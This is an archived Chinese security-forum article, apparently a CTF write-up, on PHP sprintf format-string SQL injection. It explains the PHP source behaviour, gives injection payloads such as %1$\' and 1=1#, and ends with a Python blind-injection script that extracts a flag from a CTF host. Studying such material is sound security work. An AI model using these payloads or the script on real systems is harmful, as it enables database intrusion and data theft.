@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>投稿文章：PHP sprintf格式化字符串漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>投稿文章：PHP sprintf格式化字符串漏洞</h1>
+
+<div class="meta">
+
+作者：可乐酱
+
+<br>
+
+发布时间：2019-06-01 22:45:35
+
+<br>
+
+浏览：3726
+
+&nbsp;&nbsp;
+
+评论：1
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">投稿文章：PHP sprintf格式化字符串漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-06-01 22:45:35</span>
+<span class="meta_comments"><a href="articles-51370.html#comments">1</a></span>
+                        <span class="meta_author"><a href="members-profile-12921.html" title="可乐酱" rel="author" class="article-meta-data"><i class="fa fa-user"></i>可乐酱</a></span>
+                        <span class="meta_eyes">3726</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>原理</h1>
+<p>sprintf()
+把百分号（%）符号替换成一个作为参数进行传递的变量：</p>
+<pre><code>&lt;?php
+$number = 2;
+$str = "Shanghai";
+$txt = sprintf("There are %u million cars in %s.",$number,$str);
+echo $txt;
+?&gt;</code></pre>
+<p>运行结果</p>
+<pre><code>There are 2 million cars in Shanghai.</code></pre>
+<p>定义和用法
+sprintf() 函数把格式化的字符串写入变量中。</p>
+<p>arg1、arg2、++ 参数将被插入到主字符串中的百分号（%）符号处。该函数是逐步执行的。在第一个 % 符号处，插入 arg1，在第二个 % 符号处，插入 arg2，依此类推。</p>
+<p>注释：如果 % 符号多于 arg 参数，则您必须使用占位符。占位符位于 % 符号之后，由数字和 "\$" 组成。</p>
+<pre><code>&lt;?php
+$number = 123;
+$txt = sprintf("带有两位小数：%1\$.2f
+&lt;br&gt;不带小数：%1\$u",$number);
+echo $txt;
+?&gt;</code></pre>
+<p>结果:</p>
+<pre><code>带有两位小数：123.00
+不带小数：123</code></pre>
+<h1>漏洞分析</h1>
+<p>接下来看看sprintf()的底层实现方法</p>
+<pre><code>switch (format[inpos]) {
+case 's':
+    {
+        zend_string * t;
+        zend_string * str = zval_get_tmp_string(tmp, &amp;t);
+        php_sprintf_appendstring( &amp; result, &amp;outpos, ZSTR_VAL(str), width, precision, padding, alignment, ZSTR_LEN(str), 0, expprec, 0);
+        zend_tmp_string_release(t);
+        break;
+    }
+case 'd':
+    php_sprintf_appendint( &amp; result, &amp;outpos, zval_get_long(tmp), width, padding, alignment, always_sign);
+    break;
+case 'u':
+    php_sprintf_appenduint( &amp; result, &amp;outpos, zval_get_long(tmp), width, padding, alignment);
+    break;
+case 'g':
+case 'G':
+case 'e':
+case 'E':
+case 'f':
+case 'F':
+    php_sprintf_appenddouble( &amp; result, &amp;outpos, zval_get_double(tmp), width, padding, alignment, precision, adjusting, format[inpos], always_sign);
+    break;
+case 'c':
+    php_sprintf_appendchar( &amp; result, &amp;outpos, (char) zval_get_long(tmp));
+    break;
+case 'o':
+    php_sprintf_append2n( &amp; result, &amp;outpos, zval_get_long(tmp), width, padding, alignment, 3, hexchars, expprec);
+    break;
+case 'x':
+    php_sprintf_append2n( &amp; result, &amp;outpos, zval_get_long(tmp), width, padding, alignment, 4, hexchars, expprec);
+    break;
+case 'X':
+    php_sprintf_append2n( &amp; result, &amp;outpos, zval_get_long(tmp), width, padding, alignment, 4, HEXCHARS, expprec);
+    break;
+case 'b':
+    php_sprintf_append2n( &amp; result, &amp;outpos, zval_get_long(tmp), width, padding, alignment, 1, hexchars, expprec);
+    break;
+case '%':
+    php_sprintf_appendchar( &amp; result, &amp;outpos, '%');
+    break;
+default:
+    break;
+}</code></pre>
+<p>可以看到， php源码中只对15种类型做了匹配， 其他字符类型都直接break了，php未做任何处理，直接跳过，所以导致了这个问题：
+如果我们输入<code>"%\"</code>或者<code>"%1$\"</code>,他会把反斜杠当做格式化字符的类型，然而找不到匹配的项那么<code>"%\"</code>,<code>"%1$\"</code>就因为没有经过任何处理而被替换为空。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1905/190531172129a3f9ebe2367275.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1905/190531172129a3f9ebe2367275.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1905/19053117135e01f18851e79ccd.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1905/19053117135e01f18851e79ccd.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>因此sprintf注入的原理就是</p>
+<p>我们用一个15种类型之外的 <code>"\"</code>来代替格式字符类型让函数替换为空，则“%1$\'”后面的单引号就能闭合前面的单引号，以下是一些例子帮助我们更好的理解</p>
+<p><strong>不带占位符的</strong></p>
+<pre><code>&lt;?php
+
+$sql="select * from user where username='%\' and 1=1 #';";
+$user='admin';
+echo sprintf($sql,$user);
+
+?&gt;</code></pre>
+<p>运行结果：</p>
+<pre><code>select * from user where username='' and 1=1 #';</code></pre>
+<p>注意：username=''这里是两个单引号不是双引号</p>
+<p><strong>带有占位符：</strong>
+先看不带的原样输出</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1905/19053117180a17b139d0c55aef.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1905/19053117180a17b139d0c55aef.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code>and 1=1#
+AND b='and 1=1#'
+SELECT * FROM t WHERE a='admin' AND b='and 1=1#'</code></pre>
+<p>进行绕过</p>
+<pre><code>&lt;?php
+//addslashes()函数：在预定义前面加反斜杠，预定义符有单引号（'），双引号（"），反斜杠（\），NULL
+$input = addslashes ("%1$' and 1=1#" );
+$b = sprintf ("AND b='%s'", $input );
+$sql = sprintf ("SELECT * FROM t WHERE a='%s' $b ", 'admin' );
+echo  $sql ;
+?&gt;</code></pre>
+<p>对$input与$b进行了拼接</p>
+<pre><code>$sql = sprintf ("SELECT * FROM t WHERE a='%s' AND b='%1$\' and 1=1#' ", 'admin' );</code></pre>
+<p>很明显，这个句子里面的<code>\</code>是由addsashes为了转义单引号而加上的，使用%s与<code>%1$\</code>类匹配admin，那么admin只会出现在%s里，<code>%1$\</code>为空
+所以输出</p>
+<pre><code>%1$\' and 1=1#
+AND b='%1$\' and 1=1#'
+SELECT * FROM t WHERE a='admin' AND b='' and 1=1#'</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1905/1905311722f4cc9d9e139887c0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1905/1905311722f4cc9d9e139887c0.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>对于这个问题，我们还可以这样写</p>
+<pre><code>$sql = sprintf ("SELECT * FROM table WHERE a='%1$\' AND b='%d' and 1=1#' ",'admin');</code></pre>
+<p>result:</p>
+<pre><code>SELECT * FROM t WHERE a='admin' AND b='' and 1=1#'</code></pre>
+<p>第一个格式化处匹配时为空，会让给后面的格式化匹配</p>
+<p>&nbsp;</p>
+<p>以上两个例子是吃掉'\'来使得单引号逃逸出来</p>
+<p>下面这个例子我们构造单引号</p>
+<pre><code>&lt;?php
+$input1 = '%1$c) OR 1 = 1 /*' ;
+$input2 = 39 ;
+$sql = "SELECT * FROM foo WHERE bar IN (' $input1 ') AND baz = %s" ;
+echo($sql."&lt;br&gt;");
+$sql = sprintf ( $sql , $input2 );
+echo  $sql ;</code></pre>
+<p>结果：</p>
+<pre><code>SELECT * FROM foo WHERE bar IN (' %1$c) OR 1 = 1 /* ') AND baz = %s
+SELECT * FROM foo WHERE bar IN (' ') OR 1 = 1 /* ') AND baz = 39</code></pre>
+<p>%c起到了类似chr()的效果，将数字39转化为‘，从而导致了sql注入。</p>
+<p>所以结果为：</p>
+<pre><code>SELECT * FROM foo WHERE bar IN ('') OR 1 = 1 /*) AND baz = 39</code></pre>
+<h1>实战</h1>
+<p>i春秋的 “迎圣诞，拿大奖”活动赛题
+[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ichunqiu.com%2Fbattalion%3Ft%3D1%26r%3D60469" target="_blank">https://www.ichunqiu.com/battalion?t=1&amp;amp;r=60469</a>[/url]</p>
+<p>进行fuzz时 ，当输入<code>%</code>时爆sprintf()错误</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1905/1905311717450c0206eb4efb0f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1905/1905311717450c0206eb4efb0f.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>于是构造<code>username=admin%1$\' and 1=2#</code>与 <code>username=admin%1$\' and 1=1#</code>
+于是写下脚本：</p>
+<pre><code># _*_ coding : utf-8 _*_
+import requests
+import re
+import urllib2
+
+
+headers = {
+'User-Agent' : 'Mozilla/5.0 (Windows NT 10.0; WOW64; rv:56.0) Gecko/20100101 Firefox/56.0',
+}
+
+dbname = ""
+chars = '0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz'
+url = "http://00eec0b6e68b4332b078c559e3fee6307720121e6aaf49e4.changame.ichunqiu.com/"
+for m in range(30,50):
+   for i in range(32, 126):
+       s = "%1$' or ascii(substr((select flag from flag),"+str(m)+",1))="+str(i)+"#"
+       # str1 = urllib2.quote(s)
+       str1 = s
+       data={'username' : str1, 'password' : '12313'}
+       # print str1
+       # print urllib2.unquote(str1)
+       req = requests.post(url=url, data=data,headers=headers)
+       # print req.text
+       # print req.text
+       result = re.findall('password error', req.content)
+       if result:
+           dbname = dbname + chr(i)
+           print dbname
+           print chr(i)</code></pre></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12921.html"><span>可乐酱</span></a><span class="posts">1篇文章</span><span class="posts">1篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
